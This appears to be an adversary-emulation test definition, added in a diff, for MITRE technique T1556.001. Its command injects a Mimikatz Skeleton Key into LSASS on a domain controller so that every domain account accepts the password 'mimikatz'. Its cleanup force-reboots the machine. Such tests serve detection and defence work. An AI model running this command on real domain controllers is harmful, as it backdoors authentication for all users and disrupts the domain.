@@ -1,0 +1,42 @@
+technique_id: T1556.001
+name: 'Modify Authentication Process: Domain Controller Authentication'
+platform: windows
+tests:
+- name: Skeleton Key via Mimikatz
+  description: 'Injects a Skeleton Key into LSASS on a domain controller using Mimikatz.
+    Once injected, any domain
+
+    user account can be authenticated using the password ''mimikatz'' until the domain
+    controller is rebooted.
+
+
+    This test must be run on an isolated domain controller and must not be performed
+    on a production DC.
+
+    Cleanup forces a reboot of the domain controller to evict the skeleton key from
+    LSASS memory.'
+  command: '& "#{mimikatz_path}" "privilege::debug" "misc::skeleton" "exit"
+
+    '
+  cleanup: 'Remove-Item -Path "#{directory_path}" -Recurse -ErrorAction Ignore
+
+    Restart-Computer -Force
+
+    '
+  input_arguments:
+    mimikatz_path:
+      type: path
+      default: C:\ExternalPayloads\Mimikatz\x64\mimikatz.exe
+      description: Path to the mimikatz executable
+    file_path:
+      type: path
+      default: C:\ExternalPayloads\Mimikatz\mimikatz.zip
+      description: File path where the zipped mimikatz file is downloaded to
+    mimikatz_url:
+      type: url
+      default: https://github.com/gentilkiwi/mimikatz/releases/latest/download/mimikatz_trunk.zip
+      description: The URL for the mimikatz release zip
+    directory_path:
+      type: path
+      default: C:\ExternalPayloads\Mimikatz
+      description: Directory path for mimikatz
